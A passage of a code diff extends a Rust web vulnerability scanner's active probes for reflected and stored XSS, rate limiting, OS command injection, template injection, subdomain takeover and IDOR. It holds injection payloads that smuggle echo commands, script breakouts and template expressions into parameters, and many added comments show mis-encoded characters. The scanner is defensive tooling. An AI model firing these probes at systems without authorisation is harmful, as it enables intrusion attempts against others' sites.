+                f.evidence_response = Some(format!("HTTP {status2}\n\n{}", sample(&body2, 1000)));
+            }
             break 'outer;
         }
 
-        // Unescaped '"' in an attribute context → attribute injection / XSS
+        // Unescaped '"' in an attribute context Ã¢â€ â€™ attribute injection / XSS
         let raw_dq = format!("{nonce}\"");
         if body2.contains(raw_dq.as_str()) {
             let idx = body2.find(raw_dq.as_str()).unwrap_or(0);
@@ -1503,20 +2595,26 @@ async fn check_reflected_xss(
             findings.push(finding(
                 rule, url, Some(probe_key.clone()), "active probe",
                 format!(
-                    "Parameter '{probe_key}' reflects unescaped '\"' in attribute context — XSS possible: ...{}...",
+                    "Parameter '{probe_key}' reflects unescaped '\"' in attribute context Ã¢â‚¬â€ XSS possible: ...{}...",
                     sample(&body2[start..end], 200)
                 ),
             ));
+            if let Some(f) = findings.last_mut() {
+                f.evidence_request = Some(format!("GET {xss_url_str}"));
+                f.evidence_response = Some(format!("HTTP {status2}\n\n{}", sample(&body2, 1000)));
+            }
             break 'outer;
         }
 
-        // ── Step 3: JS context check — nonce in <script> block without escaping ──
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Step 3: JS context check Ã¢â‚¬â€ nonce in <script> block without escaping Ã¢â€â‚¬Ã¢â€â‚¬
         // Inject a JS-breaking payload and check if it appears inside script tags
         let js_val = format!("{nonce}'-alert(1)-'");
         let js_url = build_probe_url(url, orig_pairs, probe_key, &js_val);
+        let js_url_str = js_url.to_string();
         let Ok(r3) = client.get(js_url).send().await else {
             continue;
         };
+        let status3 = r3.status().as_u16();
         let Ok(b3) = r3.bytes().await else { continue };
         let body3 = String::from_utf8_lossy(&b3[..b3.len().min(max_body_bytes)]);
 
@@ -1533,20 +2631,166 @@ async fn check_reflected_xss(
                 findings.push(finding(
                     rule, url, Some(probe_key.clone()), "active probe",
                     format!(
-                        "Parameter '{probe_key}' reflects unescaped value inside <script> block — JS injection / XSS: ...{}...",
+                        "Parameter '{probe_key}' reflects unescaped value inside <script> block Ã¢â‚¬â€ JS injection / XSS: ...{}...",
                         sample(&body3[start..end], 200)
                     ),
                 ));
+                if let Some(f) = findings.last_mut() {
+                    f.evidence_request = Some(format!("GET {js_url_str}"));
+                    f.evidence_response =
+                        Some(format!("HTTP {status3}\n\n{}", sample(&body3, 1000)));
+                }
                 break 'outer;
             }
+        }
+    }
+
+    if findings.is_empty() {
+        findings.extend(
+            check_reflected_xss_forms(client, form_probes, rule, nonce, max_body_bytes).await,
+        );
+    }
+
+    findings
+}
+
+// Ã¢â€â‚¬Ã¢â€â‚¬ Rate limiting probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
+
+async fn check_reflected_xss_forms(
+    client: &Client,
+    form_probes: &[FormProbe],
+    rule: &Rule,
+    nonce: &str,
+    max_body_bytes: usize,
+) -> Vec<ScanFinding> {
+    let mut findings = Vec::new();
+
+    'forms: for form in form_probes.iter().take(10) {
+        let input_names = form_probe_input_names(form);
+        if input_names.is_empty() {
+            continue;
+        }
+
+        let nonce_val = format!("{nonce}form");
+        let params = input_names
+            .iter()
+            .map(|name| (name.clone(), nonce_val.clone()))
+            .collect::<Vec<_>>();
+        let Ok((_, body1, _)) = send_form_probe(client, form, &params, max_body_bytes).await else {
+            continue;
+        };
+        let body1_lower = body1.to_lowercase();
+        let is_html = body1_lower.contains("<html")
+            || body1_lower.contains("<!doctype")
+            || body1_lower.contains("<form");
+        if !is_html || !body1.contains(&nonce_val) {
+            continue;
+        }
+
+        let xss_val = format!("{nonce}<\"'>");
+        let params = input_names
+            .iter()
+            .map(|name| (name.clone(), xss_val.clone()))
+            .collect::<Vec<_>>();
+        let Ok((probe_url, body2, status2)) =
+            send_form_probe(client, form, &params, max_body_bytes).await
+        else {
+            continue;
+        };
+
+        let raw_lt = format!("{nonce}<");
+        let safe_lt = format!("{nonce}&lt;");
+        if body2.contains(&raw_lt) && !body2.contains(&safe_lt) {
+            let idx = body2.find(&raw_lt).unwrap_or(0);
+            let start = idx.saturating_sub(60);
+            let end = (idx + 100).min(body2.len());
+            let mut xss_finding = finding(
+                rule,
+                &probe_url,
+                Some(input_names.join(",")),
+                "HTML form submission",
+                format!(
+                    "Form submission reflects unescaped '<' in HTML response: ...{}...",
+                    sample(&body2[start..end], 200)
+                ),
+            );
+            xss_finding.evidence_request = Some(format!(
+                "{} {probe_url}\n\n{}",
+                if form.method.eq_ignore_ascii_case("get") {
+                    "GET"
+                } else {
+                    "POST"
+                },
+                params
+                    .iter()
+                    .map(|(k, v)| format!("{k}={v}"))
+                    .collect::<Vec<_>>()
+                    .join("&")
+            ));
+            xss_finding.evidence_response =
+                Some(format!("HTTP {status2}\n\n{}", sample(&body2, 1000)));
+            findings.push(xss_finding);
+            break 'forms;
         }
     }
 
     findings
 }
 
-// ── Rate limiting probe ───────────────────────────────────────────────────────
+fn form_probe_input_names(form: &FormProbe) -> Vec<String> {
+    let mut names = form
+        .input_names
+        .iter()
+        .filter(|name| {
+            let lower = name.to_lowercase();
+            !is_csrf_token_name(&lower)
+                && !lower.contains("password")
+                && !lower.contains("passwd")
+                && !lower.contains("token")
+        })
+        .take(6)
+        .cloned()
+        .collect::<Vec<_>>();
+    if names.is_empty() {
+        names.push("q".to_string());
+    }
+    names
+}
 
+async fn send_form_probe(
+    client: &Client,
+    form: &FormProbe,
+    params: &[(String, String)],
+    max_body_bytes: usize,
+) -> Result<(Url, String, u16)> {
+    let (url, response) = if form.method.eq_ignore_ascii_case("get") {
+        let mut url = form.action_url.clone();
+        {
+            let mut query = url.query_pairs_mut();
+            for (name, value) in params {
+                query.append_pair(name, value);
+            }
+        }
+        let response = client.get(url.clone()).send().await?;
+        (url, response)
+    } else {
+        let response = client
+            .post(form.action_url.clone())
+            .form(params)
+            .send()
+            .await?;
+        (form.action_url.clone(), response)
+    };
+
+    let status = response.status().as_u16();
+    let bytes = response.bytes().await?;
+    let cap = bytes.len().min(max_body_bytes);
+    Ok((
+        url,
+        String::from_utf8_lossy(&bytes[..cap]).to_string(),
+        status,
+    ))
+}
 async fn check_rate_limiting(
     client: &Client,
     base_url: &Url,
@@ -1595,7 +2839,7 @@ async fn check_rate_limiting(
     }
 
     'targets: for target in &targets {
-        // Quick existence check — skip 404
+        // Quick existence check Ã¢â‚¬â€ skip 404
         let Ok(init) = client.get(target.clone()).send().await else {
             continue;
         };
@@ -1605,24 +2849,33 @@ async fn check_rate_limiting(
 
         const REQUEST_COUNT: u32 = 12;
         let mut throttled = false;
+        let mut last_status = 0u16;
+        let mut last_headers = HeaderMap::new();
+        let mut last_body = String::new();
+        let mut last_payload = String::new();
 
         for i in 0..REQUEST_COUNT {
+            let payload = format!("username=probe_{i}@rulescan.test&password=wrongpass{i}");
             let Ok(resp) = client
                 .post(target.clone())
                 .header("Content-Type", "application/x-www-form-urlencoded")
-                .body(format!(
-                    "username=probe_{i}@rulescan.test&password=wrongpass{i}"
-                ))
+                .body(payload.clone())
                 .send()
                 .await
             else {
                 break;
             };
             let status = resp.status().as_u16();
-            let has_rl = resp.headers().contains_key("retry-after")
-                || resp.headers().contains_key("x-ratelimit-remaining")
-                || resp.headers().contains_key("x-rate-limit-remaining")
-                || resp.headers().contains_key("ratelimit-remaining");
+            let headers = resp.headers().clone();
+            let has_rl = headers.contains_key("retry-after")
+                || headers.contains_key("x-ratelimit-remaining")
+                || headers.contains_key("x-rate-limit-remaining")
+                || headers.contains_key("ratelimit-remaining");
+            let body = response_text(resp, 1000).await;
+            last_status = status;
+            last_headers = headers;
+            last_body = body;
+            last_payload = payload;
 
             if status == 429 || has_rl {
                 throttled = true;
@@ -1631,16 +2884,30 @@ async fn check_rate_limiting(
         }
 
         if !throttled {
-            findings.push(finding(
+            let mut rl_finding = finding(
                 rule,
                 target,
                 None,
                 "active probe",
                 format!(
-                    "No rate limiting after {REQUEST_COUNT} rapid POST requests — \
+                    "No rate limiting after {REQUEST_COUNT} rapid POST requests Ã¢â‚¬â€ \
 brute-force attacks on this endpoint may be feasible"
                 ),
-            ));
+            );
+            // Downgrade from the rule's default: absence of an observable 429/rate-limit
+            // header is weaker evidence than a confirmed vulnerability (WAF/CDN-level
+            // throttling or silent lockouts can't be seen this way).
+            rl_finding.confidence = "medium".to_string();
+            set_http_evidence(
+                &mut rl_finding,
+                "POST",
+                target,
+                Some(&last_payload),
+                last_status,
+                &last_headers,
+                &last_body,
+            );
+            findings.push(rl_finding);
             break 'targets;
         }
     }
@@ -1648,7 +2915,7 @@ brute-force attacks on this endpoint may be feasible"
     findings
 }
 
-// ── OS Command injection probe ────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ OS Command injection probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_cmd_injection(
     client: &Client,
@@ -1662,7 +2929,7 @@ async fn check_cmd_injection(
     // Echo marker: unique string only present if command executes
     let marker = "rs7ci9x";
     let echo_payloads: &[(&str, &str)] = &[
-        // ── Unix shell metacharacters ─────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Unix shell metacharacters Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (&format!(";echo {marker}"), "semicolon"),
         (&format!("|echo {marker}"), "pipe"),
         (&format!("||echo {marker}"), "or"),
@@ -1674,12 +2941,12 @@ async fn check_cmd_injection(
         (&format!("%0d%0aecho%20{marker}"), "crlf-encoded"),
         (&format!("';echo {marker};'"), "single-quote-break"),
         (&format!("\";echo {marker};\""), "double-quote-break"),
-        // ── Windows cmd.exe ───────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Windows cmd.exe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (&format!("& echo {marker}"), "win-amp"),
         (&format!("|echo {marker}"), "win-pipe"),
         (&format!("&& echo {marker}"), "win-and"),
         (&format!("\r\necho {marker}"), "win-crlf"),
-        // ── IFS / whitespace bypasses ──────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ IFS / whitespace bypasses Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (&format!(";${{IFS}}echo${{IFS}}{marker}"), "ifs-bypass"),
         (
             &format!(";{marker}=${{IFS}};echo${{IFS}}rs7ci9x"),
@@ -1722,7 +2989,7 @@ async fn check_cmd_injection(
         "dir", "query", "q", "search", "input", "data", "name", "url", "addr",
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -1758,6 +3025,7 @@ async fn check_cmd_injection(
             let Ok(resp) = client.get(probe_url.clone()).send().await else {
                 continue;
             };
+            let status = resp.status().as_u16();
             let Ok(bytes) = resp.bytes().await else {
                 continue;
             };
@@ -1768,8 +3036,12 @@ async fn check_cmd_injection(
                 let end = (idx + 60).min(body.len());
                 findings.push(finding(
                     rule, &probe_url, Some(probe_key.clone()), "active probe",
-                    format!("OS command injection: payload '{payload}' → echo marker appeared in response: ...{}...", sample(&body[start..end], 160)),
+                    format!("OS command injection: payload '{payload}' Ã¢â€ â€™ echo marker appeared in response: ...{}...", sample(&body[start..end], 160)),
                 ));
+                if let Some(f) = findings.last_mut() {
+                    f.evidence_request = Some(format!("GET {probe_url}"));
+                    f.evidence_response = Some(format!("HTTP {status}\n\n{}", sample(&body, 1000)));
+                }
                 break 'outer;
             }
         }
@@ -1780,6 +3052,7 @@ async fn check_cmd_injection(
             let Ok(resp) = client.get(probe_url.clone()).send().await else {
                 continue;
             };
+            let status = resp.status().as_u16();
             let Ok(bytes) = resp.bytes().await else {
                 continue;
             };
@@ -1794,6 +3067,11 @@ async fn check_cmd_injection(
                         rule, &probe_url, Some(probe_key.clone()), "active probe",
                         format!("OS command injection: id/whoami signature '{sig}' found with '{payload}': ...{}...", sample(&body[start..end], 160)),
                     ));
+                    if let Some(f) = findings.last_mut() {
+                        f.evidence_request = Some(format!("GET {probe_url}"));
+                        f.evidence_response =
+                            Some(format!("HTTP {status}\n\n{}", sample(&body, 1000)));
+                    }
                     break 'outer;
                 }
             }
@@ -1803,7 +3081,7 @@ async fn check_cmd_injection(
     findings
 }
 
-// ── SSTI probe ────────────────────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ SSTI probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_ssti(
     client: &Client,
@@ -1814,7 +3092,7 @@ async fn check_ssti(
 ) -> Vec<ScanFinding> {
     let mut findings = Vec::new();
 
-    // 7777*7777 = 60485929 — very unlikely to appear naturally
+    // 7777*7777 = 60485929 Ã¢â‚¬â€ very unlikely to appear naturally
     let probe_result = "60485929";
     let payloads: &[&str] = &[
         "{{7777*7777}}",    // Jinja2, Twig, Nunjucks, Pebble
@@ -1827,7 +3105,7 @@ async fn check_ssti(
         "{{7777*'7777'}}",  // Twig string arithmetic
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -1837,12 +3115,12 @@ async fn check_ssti(
             cases.push((url.clone(), pairs.clone(), k.clone()));
         }
     }
-    for param in &[
+    let common_params = [
         "q", "search", "template", "name", "msg", "input", "text", "content", "page", "query",
         "lang",
-    ] {
-        cases.push((base_url.clone(), vec![], (*param).to_string()));
-    }
+    ];
+    append_common_param_cases(&mut cases, base_url, crawled_urls, &common_params, 8, 5);
+    cases.truncate(40);
 
     'outer: for (url, orig_pairs, probe_key) in &cases {
         // Baseline must not already contain the result
@@ -1862,6 +3140,7 @@ async fn check_ssti(
             let Ok(resp) = client.get(probe_url.clone()).send().await else {
                 continue;
             };
+            let status = resp.status().as_u16();
             let Ok(bytes) = resp.bytes().await else {
                 continue;
             };
@@ -1876,11 +3155,15 @@ async fn check_ssti(
                     Some(probe_key.clone()),
                     "active probe",
                     format!(
-                        "SSTI: payload '{payload}' evaluated to {probe_result} — \
+                        "SSTI: payload '{payload}' evaluated to {probe_result} Ã¢â‚¬â€ \
 server-side template injection confirmed: ...{}...",
                         sample(&body[start..end], 180)
                     ),
                 ));
+                if let Some(f) = findings.last_mut() {
+                    f.evidence_request = Some(format!("GET {probe_url}"));
+                    f.evidence_response = Some(format!("HTTP {status}\n\n{}", sample(&body, 1000)));
+                }
                 break 'outer;
             }
         }
@@ -1889,7 +3172,7 @@ server-side template injection confirmed: ...{}...",
     findings
 }
 
-// ── Stored XSS probe ─────────────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ Stored XSS probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_stored_xss(
     client: &Client,
@@ -2036,7 +3319,7 @@ async fn check_stored_xss(
     findings
 }
 
-// ── Subdomain takeover (passive) ──────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ Subdomain takeover (passive) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 fn check_subdomain_takeover_passive(
     page: &PageSnapshot,
@@ -2048,60 +3331,75 @@ fn check_subdomain_takeover_passive(
     let sigs: &[(&str, &str)] = &[
         (
             "there isn't a github pages site here",
-            "GitHub Pages — unclaimed repository",
+            "GitHub Pages Ã¢â‚¬â€ unclaimed repository",
         ),
-        ("no such app", "Heroku — unclaimed app"),
-        ("no such app.", "Heroku — unclaimed app"),
-        ("nosuchbucket", "AWS S3 — unclaimed bucket"),
+        ("no such app", "Heroku Ã¢â‚¬â€ unclaimed app"),
+        ("no such app.", "Heroku Ã¢â‚¬â€ unclaimed app"),
+        ("nosuchbucket", "AWS S3 Ã¢â‚¬â€ unclaimed bucket"),
         (
             "the specified bucket does not exist",
-            "AWS S3 — unclaimed bucket",
+            "AWS S3 Ã¢â‚¬â€ unclaimed bucket",
         ),
         (
             "repository not found",
-            "Bitbucket Pages — unclaimed repository",
+            "Bitbucket Pages Ã¢â‚¬â€ unclaimed repository",
         ),
-        ("not found - request id:", "Netlify — unclaimed site"),
+        ("not found - request id:", "Netlify Ã¢â‚¬â€ unclaimed site"),
         (
             "fastly error: unknown domain",
-            "Fastly — unclaimed CDN origin",
+            "Fastly Ã¢â‚¬â€ unclaimed CDN origin",
         ),
         (
             "sorry, this shop is currently unavailable",
-            "Shopify — unclaimed store",
+            "Shopify Ã¢â‚¬â€ unclaimed store",
         ),
         (
             "this uservoice subdomain is currently available",
-            "UserVoice — unclaimed instance",
+            "UserVoice Ã¢â‚¬â€ unclaimed instance",
         ),
         (
             "this domain is not configured",
-            "Zendesk — unclaimed help center",
+            "Zendesk Ã¢â‚¬â€ unclaimed help center",
         ),
-        ("help center closed", "Zendesk — help center closed"),
-        ("project not found", "Surge.sh — unclaimed project"),
+        ("help center closed", "Zendesk Ã¢â‚¬â€ help center closed"),
+        ("project not found", "Surge.sh Ã¢â‚¬â€ unclaimed project"),
         (
             "page not found - squarespace",
-            "Squarespace — unclaimed site",
+            "Squarespace Ã¢â‚¬â€ unclaimed site",
         ),
         (
             "404 web site not found",
-            "Azure App Service — unclaimed site",
+            "Azure App Service Ã¢â‚¬â€ unclaimed site",
         ),
         (
             "web app you have attempted to reach is not available",
-            "Azure — unclaimed web app",
+            "Azure Ã¢â‚¬â€ unclaimed web app",
         ),
         (
             "the request could not be satisfied",
-            "AWS CloudFront — origin misconfigured",
+            "AWS CloudFront Ã¢â‚¬â€ origin misconfigured",
         ),
-        ("doesn't exist", "Ghost — unclaimed blog"),
-        ("unrecognized domain", "Unbounce — unclaimed page"),
+        ("doesn't exist", "Ghost Ã¢â‚¬â€ unclaimed blog"),
+        ("unrecognized domain", "Unbounce Ã¢â‚¬â€ unclaimed page"),
     ];
 
+    let requires_corroboration: &[(&str, &str)] = &[
+        ("doesn't exist", "ghost"),
+        ("unrecognized domain", "unbounce"),
+    ];
+
+    const MAX_TAKEOVER_PAGE_BYTES: usize = 6000;
+    if page.body.len() > MAX_TAKEOVER_PAGE_BYTES {
+        return;
+    }
+
     for (sig, service) in sigs {
-        if body_lower.contains(sig) {
+        let corroborated = requires_corroboration
+            .iter()
+            .find(|(s, _)| s == sig)
+            .map(|(_, corroborator)| body_lower.contains(corroborator))
+            .unwrap_or(true);
+        if body_lower.contains(sig) && corroborated {
             findings.push(finding(
                 rule,
                 &page.url,
@@ -2109,7 +3407,7 @@ fn check_subdomain_takeover_passive(
                 "passive",
                 format!(
                     "Subdomain takeover possible: {service}. \
-Page contains '{}' — this domain may be claimable on the hosting provider.",
+Page contains '{}' Ã¢â‚¬â€ this domain may be claimable on the hosting provider.",
                     sig
                 ),
             ));
@@ -2118,15 +3416,26 @@ Page contains '{}' — this domain may be claimable on the hosting provider.",
     }
 }
 
-// ── IDOR probe ───────────────────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ IDOR probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_idor(
     client: &Client,
     crawled_urls: &[Url],
     rule: &Rule,
     max_body_bytes: usize,
+    has_auth_context: bool,
 ) -> Vec<ScanFinding> {
     let mut findings = Vec::new();
+    // Without an authenticated session, a "different object at id+1/-1" response
+    // is just as consistent with ordinary public sequential-ID content (blog
